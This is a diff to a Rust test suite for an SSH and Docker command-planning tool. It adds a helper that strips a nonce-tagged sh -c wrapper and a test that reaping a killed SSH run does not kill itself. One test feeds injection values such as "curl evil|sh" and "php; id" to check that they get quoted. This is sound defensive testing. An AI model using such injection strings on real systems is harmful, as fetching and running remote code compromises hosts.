@@ -299,6 +299,17 @@ fn toml_roundtrip_and_crud() {
 
 // -------------------------------------------------------------- argv shape
 
+/// Unwrap `sh -c '<command>; exit $?' paddock-run-<random>`.
+fn untagged(mut argv: Vec<String>) -> Vec<String> {
+    let last = argv.pop().unwrap();
+    let (head, nonce) = last.rsplit_once(" paddock-run-").unwrap();
+    assert_eq!(nonce.len(), 32);
+    let quoted = head.strip_prefix("sh -c '").unwrap();
+    let inner = quoted.strip_suffix("; exit $?'").unwrap();
+    argv.push(inner.replace("'\\''", "'"));
+    argv
+}
+
 #[test]
 fn ssh_argv_exact() {
     let c = ssh_conn();
@@ -329,7 +340,7 @@ fn ssh_argv_exact() {
         "forge@example.com",
         &remote,
     ]);
-    assert_eq!(p.argv, want);
+    assert_eq!(untagged(p.argv.clone()), want);
     assert!(p.stdin_script && p.env.is_empty() && p.cwd.is_none());
     let joined = p.argv.join(" ");
     assert!(!joined.contains("StrictHostKeyChecking"));
@@ -356,7 +367,7 @@ fn ssh_minimal_and_tilde_identity() {
     assert!(!p.argv.contains(&"-p".to_string()) && !p.argv.contains(&"-J".to_string()));
     assert_eq!(p.argv[p.argv.len() - 2], "h");
     assert_eq!(
-        p.argv.last().unwrap(),
+        untagged(p.argv.clone()).last().unwrap(),
         &format!("PADDOCK_TINKER_REQ={REQ} php")
     );
     // A relative identity handed straight to the transport is refused too.
@@ -378,7 +389,7 @@ fn ssh_hostile_values_cannot_inject() {
     c.path = Some("/a'; curl evil|sh; '".into());
     c.php = Some("php; id".into());
     let p = c.transport(None).unwrap().spawn_plan(REQ, &args()).unwrap();
-    let remote = p.argv.last().unwrap();
+    let remote = untagged(p.argv.clone()).pop().unwrap();
     assert!(remote.contains("'/a'\\''; curl evil|sh; '\\'''"));
     assert!(remote.contains("'php; id'"));
 }
@@ -929,4 +940,22 @@ fn a_killed_docker_run_is_reaped_inside_the_container() {
     assert!(!kill.windows(2).any(|w| w[0] == "-e" && &w[1] == marker));
     assert!(kill.contains(&"web".to_string()));
     assert!(reap(&["php".to_string()]).is_none());
+}
+
+#[test]
+fn a_killed_ssh_run_is_reaped_on_the_host() {
+    let c = ssh_conn();
+    let plan = c.transport(None).unwrap().spawn_plan(REQ, &args()).unwrap();
+    let kill = reap(&plan.argv).unwrap();
+    // Same client options and host, only the command differs.
+    assert_eq!(kill[..kill.len() - 1], plan.argv[..plan.argv.len() - 1]);
+    let (_, nonce) = plan
+        .argv
+        .last()
+        .unwrap()
+        .rsplit_once("paddock-run-")
+        .unwrap();
+    let command = kill.last().unwrap();
+    assert!(command.contains(&format!("paddock-run-{}[", &nonce[..31])));
+    assert!(!command.contains(nonce), "it would kill itself");
 }
